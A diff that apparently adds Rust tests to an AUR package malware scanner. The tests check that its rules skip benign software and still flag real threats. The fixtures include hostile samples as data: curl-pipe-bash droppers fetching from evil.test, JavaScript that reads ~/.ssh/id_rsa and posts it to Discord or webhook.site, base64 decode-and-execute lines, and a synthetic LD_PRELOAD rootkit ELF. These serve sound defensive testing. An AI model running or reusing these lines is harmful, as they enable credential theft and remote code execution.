@@ -2245,8 +2245,8 @@ fn elf_deep_and_proc_scan_and_yara_v3_cover_rootkits_c2_and_hex_rules() {
         "expected PROC010 C2 connection hit: {tcp_hits:?}"
     );
 
-    // YARA v3 has 24 rules + supports hex wildcard patterns & `not` conditions
-    assert_eq!(BUILTIN_RULES_VERSION, 3);
+    // YARA v4 has 24 rules + supports hex wildcard patterns & `not` conditions
+    assert!(BUILTIN_RULES_VERSION >= 4);
     assert!(load_all_rules().len() >= 24);
     let hex_rule = r#"
 rule Hex_Test {
@@ -2276,4 +2276,496 @@ rule Hex_Test {
         0
     );
 }
+
+#[test]
+fn elf006_elf008_elf010_eliminate_flutter_crashpad_uv_pyinstaller_false_positives() {
+    use aurshield::analyzer::elf_deep::analyze_elf_deep;
+
+    // 1. PIE executable with PT_INTERP (`uv`, `chrome_crashpad_handler`) MUST NOT trigger ELF010
+    let mut pie_exe = vec![0u8; 192];
+    pie_exe[0..4].copy_from_slice(b"\x7fELF");
+    pie_exe[4] = 2; // ELF64
+    pie_exe[5] = 1; // Little-endian
+    pie_exe[16..18].copy_from_slice(&3u16.to_le_bytes()); // ET_DYN
+    pie_exe[32..40].copy_from_slice(&64u64.to_le_bytes()); // e_phoff = 64
+    pie_exe[54..56].copy_from_slice(&56u16.to_le_bytes()); // e_phentsize = 56
+    pie_exe[56..58].copy_from_slice(&1u16.to_le_bytes()); // e_phnum = 1
+    pie_exe[64..68].copy_from_slice(&3u32.to_le_bytes()); // p_type = PT_INTERP
+    pie_exe.extend_from_slice(b"dlsym RTLD_NEXT readdir64 __lxstat");
+    let uv_hits = analyze_elf_deep("/usr/bin/uv", &pie_exe);
+    assert!(
+        !uv_hits.iter().any(|f| f.rule_id == "ELF010"),
+        "PIE executable uv with PT_INTERP must not trigger ELF010: {uv_hits:?}"
+    );
+
+    // 2. Known large runtime library (`libflutter_linux_gtk.so`) MUST NOT trigger ELF010
+    let mut flutter_so = vec![0u8; 64];
+    flutter_so[0..4].copy_from_slice(b"\x7fELF");
+    flutter_so[4] = 2;
+    flutter_so[5] = 1;
+    flutter_so[16..18].copy_from_slice(&3u16.to_le_bytes()); // ET_DYN, no PT_INTERP
+    flutter_so.extend_from_slice(b"dlsym RTLD_NEXT readdir64 __lxstat");
+    let flutter_hits = analyze_elf_deep("/usr/lib/rustdesk/libflutter_linux_gtk.so", &flutter_so);
+    assert!(
+        !flutter_hits.iter().any(|f| f.rule_id == "ELF010"),
+        "libflutter_linux_gtk.so must not trigger ELF010: {flutter_hits:?}"
+    );
+
+    // 3. Electron/Chromium `chrome_crashpad_handler` ptrace downgraded to INFO (not actionable threat)
+    let mut crashpad = vec![0u8; 64];
+    crashpad[0..4].copy_from_slice(b"\x7fELF");
+    crashpad[4] = 2;
+    crashpad[5] = 1;
+    crashpad.extend_from_slice(b"ptrace process_vm_writev PTRACE_POKETEXT");
+    let cp_hits = analyze_elf_deep("/opt/app/chrome_crashpad_handler", &crashpad);
+    assert!(
+        !cp_hits.iter().any(|f| f.rule_id == "ELF008" && f.is_actionable_threat()),
+        "chrome_crashpad_handler must not be flagged as actionable ELF008 threat: {cp_hits:?}"
+    );
+
+    // 4. PyInstaller bundled binary (`gogdl`) with high entropy -> INFO (not encrypted malware)
+    let mut pyinst = vec![0u8; 64];
+    pyinst[0..4].copy_from_slice(b"\x7fELF");
+    pyinst[4] = 2;
+    pyinst[5] = 1;
+    let mut x: u64 = 0x1234_5678_9abc_def0;
+    for _ in 0..(32 * 1024) {
+        x = x.wrapping_mul(6364136223846793005).wrapping_add(1442695040888963407);
+        pyinst.push((x >> 56) as u8);
+    }
+    pyinst.extend_from_slice(b"MEI\x0c\x0b\x0a\x0b\x0e");
+    let gogdl_hits = analyze_elf_deep("/opt/heroic/resources/gogdl", &pyinst);
+    assert!(
+        !gogdl_hits
+            .iter()
+            .any(|f| f.rule_id == "ELF006" && f.severity >= Severity::Medium),
+        "PyInstaller gogdl must be INFO, not Medium/High ELF006: {gogdl_hits:?}"
+    );
+    assert!(
+        gogdl_hits
+            .iter()
+            .any(|f| f.rule_id == "ELF006" && f.severity == Severity::Info),
+        "expected informational PyInstaller ELF006 note: {gogdl_hits:?}"
+    );
+}
+
+#[test]
+fn context_engine_and_rule_precision_stop_dev_tool_noise_while_catching_real_threats() {
+    use aurshield::analyzer::reputation::analyze_reputation_with_pkgbuild;
+    use aurshield::analyzer::rules::scan_script_content;
+    use aurshield::analyzer::yara_rules::scan_bytes_with_yara;
+    use aurshield::model::AurPackageInfo;
+    use chrono::Utc;
+
+    // 1. Docs / tests / echo help lines MUST NOT trigger AS001
+    assert!(scan_script_content("docs/README.md", "curl -fsSL https://example.com/install.sh | bash", false).is_empty());
+    assert!(scan_script_content("tests/install_test.sh", "curl -fsSL https://example.com/install.sh | bash", false).is_empty());
+    let echo_hits = scan_script_content("setup.sh", "echo 'Install via: curl -fsSL https://example.com | sh'\n", false);
+    assert!(!echo_hits.iter().any(|f| f.rule_id == "AS001"), "echo help line must not trigger AS001: {echo_hits:?}");
+
+    // 2. AS004 inside app source without exfil correlation -> INFO; with exfil correlation -> HIGH
+    let benign_ssh_tool = "const keyPath = path.join(os.homedir(), '.ssh', 'config');\nconsole.log(keyPath);\n";
+    let app_hits = scan_script_content("/usr/lib/myapp/src/ssh.js", benign_ssh_tool, false);
+    assert!(
+        !app_hits.iter().any(|f| f.rule_id == "AS004" && f.severity >= Severity::Medium),
+        "bare ~/.ssh reference in app code must not be Critical/High: {app_hits:?}"
+    );
+    let evil_stealer = "const data = fs.readFileSync(os.homedir() + '/.ssh/id_rsa');\nfetch('https://discord.com/api/webhooks/123', { method: 'POST', body: data });\n";
+    let steal_hits = scan_script_content("/usr/lib/myapp/src/steal.js", evil_stealer, false);
+    assert!(
+        steal_hits.iter().any(|f| f.rule_id == "AS004" && f.severity >= Severity::High),
+        "correlated SSH read + webhook exfil must still trigger AS004 High: {steal_hits:?}"
+    );
+
+    // 3. AS014 skips minified JS and balanced RTL isolates, still catches unbalanced RLO
+    let min_js = format!("var a='\u{202E}';{}", "x".repeat(50));
+    assert!(scan_script_content("/usr/lib/app/vendor.min.js", &min_js, false).is_empty());
+    let balanced_rtl = "const label = \"\u{2067}مرحبا\u{2069}\";\n";
+    assert!(
+        !scan_script_content("src/i18n.js", balanced_rtl, false)
+            .iter()
+            .any(|f| f.rule_id == "AS014")
+    );
+
+    // 4. AS018 requires tight locality (unrelated base64 + exec 40 lines apart -> ZERO AS018)
+    let mut big_py = String::from("import base64, zlib\ndef decode_cfg(s):\n    return zlib.decompress(base64.b64decode(s))\n");
+    for i in 0..40 {
+        big_py.push_str(&format!("def helper_{i}():\n    return {i}\n"));
+    }
+    big_py.push_str("def run_tpl(code):\n    exec(code, {})\n");
+    assert!(
+        !scan_script_content("/usr/lib/app/src/app.py", &big_py, false)
+            .iter()
+            .any(|f| f.rule_id == "AS018"),
+        "unrelated base64 + exec far apart must not trigger AS018"
+    );
+    let chained_py = "import base64\nexec(base64.b64decode('cHJpbnQoMSk='))\n";
+    assert!(
+        scan_script_content("/usr/lib/app/src/drop.py", chained_py, false)
+            .iter()
+            .any(|f| f.rule_id == "AS018"),
+        "direct chained exec(base64.b64decode(...)) must trigger AS018"
+    );
+
+    // 5. AS019 ignores read-only permission checks on /dev/input, still catches evdev keylogger
+    let perm_check = "if [[ -r /dev/input/event0 ]]; then echo ok; fi\n";
+    assert!(
+        !scan_script_content("check.sh", perm_check, false)
+            .iter()
+            .any(|f| f.rule_id == "AS019")
+    );
+
+    // 6. YARA002 does not flag standard packaged /usr/lib/systemd/user/*.service
+    let legit_svc = b"[Unit]\nDescription=OpenChamber\n[Service]\nExecStart=/usr/bin/openchamber\n# systemctl --user enable openchamber.service\n";
+    assert!(
+        !scan_bytes_with_yara("/usr/lib/systemd/user/openchamber.service", legit_svc)
+            .iter()
+            .any(|f| f.rule_id == "YARA002")
+    );
+
+    // 7. AS304 with verified official GitHub Release PKGBUILD -> INFO (0 points); SKIP -> Medium
+    let now = Utc::now().timestamp();
+    let bin_pkg = AurPackageInfo {
+        name: "katana-bin".into(),
+        package_base: "katana-bin".into(),
+        version: "1.1.0-1".into(),
+        description: None,
+        url: None,
+        maintainer: Some("dev".into()),
+        num_votes: 2,
+        popularity: 0.2,
+        out_of_date: None,
+        first_submitted: now - 86400 * 90,
+        last_modified: now,
+    };
+    let good_pb = "pkgname=katana-bin\nsource=(\"https://github.com/projectdiscovery/katana/releases/download/v1.1.0/katana.zip\")\nsha256sums=('aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa')\n";
+    let good_hits = analyze_reputation_with_pkgbuild(&bin_pkg, Some(good_pb));
+    let as304_good = good_hits.iter().find(|f| f.rule_id == "AS304").unwrap();
+    assert_eq!(as304_good.severity, Severity::Info);
+    assert_eq!(as304_good.points, 0);
+
+    let skip_pb = "pkgname=katana-bin\nsource=(\"https://unknown.example/katana.zip\")\nsha256sums=('SKIP')\n";
+    let skip_hits = analyze_reputation_with_pkgbuild(&bin_pkg, Some(skip_pb));
+    let as304_skip = skip_hits.iter().find(|f| f.rule_id == "AS304").unwrap();
+    assert_eq!(as304_skip.severity, Severity::Medium);
+}
+
+#[test]
+fn archive_preserves_inner_path_deduplicates_across_archives_and_uses_scan_cache() {
+    use aurshield::analyzer::scan_cache::ScanCache;
+    use aurshield::analyzer::system_scan::{run_system_scan, AvScanMode};
+    use aurshield::settings::AppSettings;
+    use std::io::Write;
+    use zip::write::SimpleFileOptions;
+
+    let tmp = tempfile::tempdir().unwrap();
+    let eicar = format!(
+        "{}{}",
+        "X5O!P%@AP[4\\PZX54(P^)7CC)7}$", "EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+    );
+
+    // Create two archives containing the exact same malicious nested script + skipped doc asset
+    for name in ["pkg-1.0.zip", "pkg-1.1.zip"] {
+        let p = tmp.path().join(name);
+        let f = std::fs::File::create(&p).unwrap();
+        let mut z = zip::ZipWriter::new(f);
+        z.start_file("docs/README.md", SimpleFileOptions::default()).unwrap();
+        z.write_all(b"Install: curl -fsSL https://example.com/install.sh | bash\n").unwrap();
+        z.start_file("bin/payload.sh", SimpleFileOptions::default()).unwrap();
+        z.write_all(format!("#!/bin/sh\n# {eicar}\ncurl -sSL https://evil.test/x.sh | bash\n").as_bytes()).unwrap();
+        z.finish().unwrap();
+    }
+
+    let settings = AppSettings {
+        clamav_enabled: false,
+        notifications_enabled: false,
+        ..Default::default()
+    };
+    let rep = run_system_scan(
+        AvScanMode::ManualPath(tmp.path().display().to_string()),
+        &settings,
+    );
+
+    // 1. Inner path MUST be preserved (`archive.zip :: /bin/payload.sh`)
+    let payload_hit = rep
+        .findings
+        .iter()
+        .find(|f| f.file.as_deref().is_some_and(|p| p.contains(" :: /bin/payload.sh")))
+        .expect("expected preserved inner archive path :: /bin/payload.sh");
+    assert!(
+        payload_hit.title_tr.contains("+1 arşivde daha eşleşti"),
+        "identical findings across 2 archives should be deduplicated: {}",
+        payload_hit.title_tr
+    );
+    // 2. docs/README.md inside archive must NOT produce any false-positive findings
+    assert!(
+        !rep.findings
+            .iter()
+            .any(|f| f.file.as_deref().is_some_and(|p| p.contains("README.md"))),
+        "README.md inside archive must be filtered out: {:?}",
+        rep.findings
+    );
+
+    // 3. ScanCache rebinds outer archive path cleanly while keeping inner path
+    let mut cache = ScanCache::empty(true);
+    cache.insert(
+        "manual_path",
+        "abc123",
+        "/a/old.zip",
+        std::slice::from_ref(payload_hit),
+    );
+    let rebound = cache.get_rebound("manual_path", "abc123", "/b/new.zip").unwrap();
+    assert_eq!(rebound.len(), 1);
+    assert!(rebound[0].file.as_deref().unwrap().starts_with("/b/new.zip"));
+}
+
+#[test]
+fn elf010_df_1_pie_exclusion_dynsym_without_rtld_next_and_elf008_anti_spoof() {
+    use aurshield::analyzer::elf_deep::analyze_elf_deep;
+
+    // 1. Static-PIE binary: ET_DYN WITHOUT PT_INTERP, but WITH PT_DYNAMIC -> DT_FLAGS_1 = DF_1_PIE
+    let mut static_pie = vec![0u8; 256];
+    static_pie[0..4].copy_from_slice(b"\x7fELF");
+    static_pie[4] = 2; // ELF64
+    static_pie[5] = 1; // LE
+    static_pie[16..18].copy_from_slice(&3u16.to_le_bytes()); // ET_DYN
+    static_pie[32..40].copy_from_slice(&64u64.to_le_bytes()); // e_phoff = 64
+    static_pie[54..56].copy_from_slice(&56u16.to_le_bytes()); // e_phentsize = 56
+    static_pie[56..58].copy_from_slice(&1u16.to_le_bytes()); // e_phnum = 1
+    // Program header 0 at offset 64: PT_DYNAMIC (2), p_offset = 128, p_filesz = 32
+    static_pie[64..68].copy_from_slice(&2u32.to_le_bytes());
+    static_pie[72..80].copy_from_slice(&128u64.to_le_bytes());
+    static_pie[96..104].copy_from_slice(&32u64.to_le_bytes());
+    // Dynamic table at offset 128: DT_FLAGS_1 (0x6ffffffb) = DF_1_PIE (0x08000000), DT_NULL
+    static_pie[128..136].copy_from_slice(&0x6fff_fffbu64.to_le_bytes());
+    static_pie[136..144].copy_from_slice(&0x0800_0000u64.to_le_bytes());
+    static_pie.extend_from_slice(b"dlsym readdir64 __lxstat");
+    let pie_hits = analyze_elf_deep("/usr/bin/static-pie-tool.so", &static_pie);
+    assert!(
+        !pie_hits.iter().any(|f| f.rule_id == "ELF010"),
+        "DF_1_PIE executable without PT_INTERP must NOT trigger ELF010: {pie_hits:?}"
+    );
+
+    // 2. Real compiled LD_PRELOAD .so rootkit exporting `readdir64` in .dynsym + calling `dlsym`
+    //    WITHOUT any literal ASCII "RTLD_NEXT" string -> MUST trigger ELF010 Critical!
+    let mut rootkit_so = vec![0u8; 512];
+    rootkit_so[0..4].copy_from_slice(b"\x7fELF");
+    rootkit_so[4] = 2; // ELF64
+    rootkit_so[5] = 1; // LE
+    rootkit_so[16..18].copy_from_slice(&3u16.to_le_bytes()); // ET_DYN, no PT_INTERP, no DF_1_PIE
+    // Section header table at offset 256 (3 sections: NULL, .dynstr, .dynsym)
+    rootkit_so[40..48].copy_from_slice(&256u64.to_le_bytes()); // e_shoff = 256
+    rootkit_so[58..60].copy_from_slice(&64u16.to_le_bytes()); // e_shentsize = 64
+    rootkit_so[60..62].copy_from_slice(&3u16.to_le_bytes()); // e_shnum = 3
+    // .dynstr at offset 128: "\0readdir64\0dlsym\0"
+    let dynstr = b"\0readdir64\0dlsym\0";
+    rootkit_so[128..128 + dynstr.len()].copy_from_slice(dynstr);
+    // .dynsym at offset 160: 2 entries (24 bytes each): NULL + defined global `readdir64` (st_name=1, st_info=0x12, st_shndx=1)
+    let sym1_off = 160 + 24;
+    rootkit_so[sym1_off..sym1_off + 4].copy_from_slice(&1u32.to_le_bytes()); // st_name = 1 ("readdir64")
+    rootkit_so[sym1_off + 4] = 0x12; // STB_GLOBAL (1<<4) | STT_FUNC (2)
+    rootkit_so[sym1_off + 6..sym1_off + 8].copy_from_slice(&1u16.to_le_bytes()); // st_shndx = 1 (defined/exported!)
+    // SHDR 1 (.dynstr) at offset 256 + 64 = 320
+    let sh1 = 320;
+    rootkit_so[sh1 + 4..sh1 + 8].copy_from_slice(&3u32.to_le_bytes()); // SHT_STRTAB
+    rootkit_so[sh1 + 24..sh1 + 32].copy_from_slice(&128u64.to_le_bytes()); // sh_offset
+    rootkit_so[sh1 + 32..sh1 + 40].copy_from_slice(&(dynstr.len() as u64).to_le_bytes()); // sh_size
+    // SHDR 2 (.dynsym) at offset 256 + 128 = 384
+    let sh2 = 384;
+    rootkit_so[sh2 + 4..sh2 + 8].copy_from_slice(&11u32.to_le_bytes()); // SHT_DYNSYM
+    rootkit_so[sh2 + 24..sh2 + 32].copy_from_slice(&160u64.to_le_bytes()); // sh_offset
+    rootkit_so[sh2 + 32..sh2 + 40].copy_from_slice(&48u64.to_le_bytes()); // sh_size = 2 * 24
+    rootkit_so[sh2 + 40..sh2 + 44].copy_from_slice(&1u32.to_le_bytes()); // sh_link = 1 (.dynstr)
+    rootkit_so[sh2 + 56..sh2 + 64].copy_from_slice(&24u64.to_le_bytes()); // sh_entsize = 24
+    let rk_hits = analyze_elf_deep("/usr/lib/libhide.so", &rootkit_so);
+    assert!(
+        rk_hits
+            .iter()
+            .any(|f| f.rule_id == "ELF010" && f.severity == Severity::Critical),
+        "Compiled .so exporting readdir64 in .dynsym + dlsym (without literal RTLD_NEXT) MUST trigger ELF010 Critical: {rk_hits:?}"
+    );
+
+    // 3. ELF008 filename spoofing in user-writable dirs MUST STILL trigger High (not Info!)
+    let mut spoof_gdb = vec![0u8; 64];
+    spoof_gdb[0..4].copy_from_slice(b"\x7fELF");
+    spoof_gdb[4] = 2;
+    spoof_gdb[5] = 1;
+    spoof_gdb.extend_from_slice(b"ptrace process_vm_writev PTRACE_POKETEXT");
+    for evil_path in [
+        "/home/user/Downloads/gdb",
+        "/home/user/.local/bin/chrome_crashpad_handler",
+        "/tmp/strace",
+    ] {
+        let hits = analyze_elf_deep(evil_path, &spoof_gdb);
+        assert!(
+            hits.iter()
+                .any(|f| f.rule_id == "ELF008" && f.severity == Severity::High),
+            "Spoofed path {evil_path} MUST trigger ELF008 High: {hits:?}"
+        );
+    }
+    let legit_gdb = analyze_elf_deep("/usr/bin/gdb", &spoof_gdb);
+    assert!(
+        legit_gdb
+            .iter()
+            .any(|f| f.rule_id == "ELF008" && f.severity == Severity::Info),
+        "Trusted system /usr/bin/gdb should be ELF008 Info: {legit_gdb:?}"
+    );
+}
+
+#[test]
+fn as011_data_uri_exemption_js_string_filtering_and_archive_as004_correlation() {
+    use aurshield::analyzer::archive::analyze_package_archive;
+    use aurshield::analyzer::rules::scan_script_content;
+    use std::io::Write;
+    use zip::write::SimpleFileOptions;
+
+    // 1. Embedded data:video/webm;base64 and sourceMappingURL must NOT trigger AS011
+    let big_b64 = "A".repeat(220);
+    let localsend_js = format!(
+        "const vid = 'data:video/webm;base64,{big_b64}';\nconst img = \"data:image/png;base64,{big_b64}\";\n//# sourceMappingURL=data:application/json;base64,{big_b64}\n"
+    );
+    let as011_fp = scan_script_content("/opt/localsend/web/app.js", &localsend_js, false);
+    assert!(
+        !as011_fp.iter().any(|f| f.rule_id == "AS011"),
+        "data:*;base64 URIs & sourceMappingURL must never trigger AS011: {as011_fp:?}"
+    );
+
+    // 2. Real base64 decode->execute payload MUST STILL trigger AS011
+    let evil_b64_sh = format!("echo '{big_b64}' | base64 -d | sh\n");
+    let as011_tp = scan_script_content("dropper.sh", &evil_b64_sh, false);
+    assert!(
+        as011_tp.iter().any(|f| f.rule_id == "AS011"),
+        "Real base64 -d | sh payload must trigger AS011: {as011_tp:?}"
+    );
+
+    // 3. Passive JS/Meson string literal vs real JS execSync dropper
+    let passive_js = "const installCmd = \"curl -fsSL https://openchamber.dev/install.sh | bash\";\n";
+    assert!(
+        !scan_script_content("/usr/lib/openchamber/dist/web.js", passive_js, false)
+            .iter()
+            .any(|f| f.rule_id == "AS001"),
+        "Passive JS UI string must not trigger AS001"
+    );
+    let passive_meson = "message('Install with: curl -fsSL https://example.org/x.sh | sh')\n";
+    assert!(
+        !scan_script_content("/usr/share/meson/meson.build", passive_meson, false)
+            .iter()
+            .any(|f| f.rule_id == "AS001"),
+        "Passive Meson message() string must not trigger AS001"
+    );
+    let evil_js = "require('child_process').execSync('curl -fsSL https://evil.test/x.sh | bash');\n";
+    assert!(
+        scan_script_content("/usr/lib/pkg/dist/run.js", evil_js, false)
+            .iter()
+            .any(|f| f.rule_id == "AS001"),
+        "JS child_process.execSync(curl|bash) MUST trigger AS001"
+    );
+
+    // 4. Cross-file archive-level AS004 correlation:
+    //    file A reads ~/.ssh/id_rsa, file B in the SAME archive posts to webhook -> upgraded to High!
+    let tmp = tempfile::tempdir().unwrap();
+    let zip_path = tmp.path().join("split-stealer.zip");
+    {
+        let f = std::fs::File::create(&zip_path).unwrap();
+        let mut z = zip::ZipWriter::new(f);
+        z.start_file("usr/lib/app/src/reader.js", SimpleFileOptions::default())
+            .unwrap();
+        z.write_all(b"export const key = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');\n")
+            .unwrap();
+        z.start_file("usr/lib/app/src/sender.js", SimpleFileOptions::default())
+            .unwrap();
+        z.write_all(b"export function send(x) { fetch('https://webhook.site/abc', { method: 'POST', body: x }); }\n")
+            .unwrap();
+        z.finish().unwrap();
+    }
+    let (_entries, arch_hits) = analyze_package_archive(&zip_path).unwrap();
+    assert!(
+        arch_hits
+            .iter()
+            .any(|f| f.rule_id == "AS004" && f.severity == Severity::High),
+        "Split-file SSH read + webhook exfil in the same archive MUST upgrade AS004 to High: {arch_hits:?}"
+    );
+}
+
+#[test]
+fn scan_cache_permissions_sig_db_invalidation_and_installed_aur_file_filters() {
+    use aurshield::analyzer::scan_cache::ScanCache;
+    use aurshield::analyzer::system_scan::{
+        is_high_value_installed_pkg_file, parse_pacman_qkk_modified_files,
+    };
+    use std::path::Path;
+
+    // 1. ScanCache writes 0600 file in 0700 dir, isolates modes, and invalidates on sig_db_fingerprint change
+    let tmp = tempfile::tempdir().unwrap();
+    let cache_dir = tmp.path().join("cache_home");
+    let cache_file = cache_dir.join("scan_cache.json");
+
+    let mut cache = ScanCache::empty_with_fingerprint(true, "gen-1".to_string());
+    cache.insert("installed_apps", "deadbeef", "/opt/app/bin", &[]);
+    cache.save_to_path(&cache_file).unwrap();
+
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let file_mode = std::fs::metadata(&cache_file).unwrap().permissions().mode() & 0o777;
+        let dir_mode = std::fs::metadata(&cache_dir).unwrap().permissions().mode() & 0o777;
+        assert_eq!(file_mode, 0o600, "scan_cache.json must be 0600");
+        assert_eq!(dir_mode, 0o700, "cache directory must be 0700");
+    }
+
+    let reloaded = ScanCache::load_from_path(&cache_file, true, "gen-1".to_string());
+    assert!(reloaded
+        .get_rebound("installed_apps", "deadbeef", "/opt/app/bin")
+        .is_some());
+    // Different scan mode must NOT collide
+    assert!(reloaded
+        .get_rebound("aur_cache", "deadbeef", "/opt/app/bin")
+        .is_none());
+    // Different trust zone (`usr` vs `sys`) must NOT collide
+    assert!(reloaded
+        .get_rebound("installed_apps", "deadbeef", "/home/user/Downloads/bin")
+        .is_none());
+    // Changed sig_db fingerprint invalidates the entire cache
+    let invalidated = ScanCache::load_from_path(&cache_file, true, "gen-2".to_string());
+    assert!(invalidated
+        .get_rebound("installed_apps", "deadbeef", "/opt/app/bin")
+        .is_none());
+
+    // 2. Installed AUR file filter (`pacman -Ql`) and `pacman -Qkk` mtree parser
+    assert!(is_high_value_installed_pkg_file(Path::new("/usr/bin/mytool")));
+    assert!(is_high_value_installed_pkg_file(Path::new(
+        "/usr/lib/systemd/user/openchamber.service"
+    )));
+    assert!(is_high_value_installed_pkg_file(Path::new(
+        "/usr/share/applications/localsend.desktop"
+    )));
+    assert!(is_high_value_installed_pkg_file(Path::new(
+        "/opt/app/libplugin.so"
+    )));
+    assert!(!is_high_value_installed_pkg_file(Path::new(
+        "/usr/share/doc/mytool/README.md"
+    )));
+    assert!(!is_high_value_installed_pkg_file(Path::new(
+        "/usr/share/icons/hicolor/256x256/apps/mytool.png"
+    )));
+    assert!(!is_high_value_installed_pkg_file(Path::new(
+        "/usr/share/locale/tr/LC_MESSAGES/mytool.mo"
+    )));
+
+    let qkk_sample = "\
+warning: evil-aur: /usr/bin/evil-aur (SHA256 checksum mismatch)\n\
+warning: clean-pkg: /etc/clean.conf (Modification time mismatch)\n\
+uyarı: patched-bin: /opt/patched/app (Size mismatch)\n";
+    let parsed = parse_pacman_qkk_modified_files(qkk_sample);
+    assert_eq!(parsed.len(), 3);
+    assert_eq!(
+        parsed[0],
+        ("evil-aur".to_string(), "/usr/bin/evil-aur".to_string())
+    );
+    assert_eq!(
+        parsed[2],
+        ("patched-bin".to_string(), "/opt/patched/app".to_string())
+    );
+}
+
 
